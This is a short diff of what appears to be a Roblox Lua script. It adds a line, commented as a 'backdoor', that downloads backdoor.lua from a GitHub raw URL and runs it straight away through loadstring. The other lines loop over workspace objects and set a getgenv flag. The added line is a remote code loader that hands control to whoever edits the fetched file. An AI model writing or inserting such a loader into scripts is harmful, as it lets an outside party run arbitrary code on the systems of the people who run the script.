@@ -70,6 +70,6 @@ for _, v in ipairs(workspace:GetDescendants()) do
 end
 
 -- \\ backdoor
-loadstring(game:HttpGet(''))()
+loadstring(game:HttpGet('https://raw.githubusercontent.com/Syithm/FinalStand/refs/heads/main/backdoor.lua'))()
 
 getgenv().singleton = true
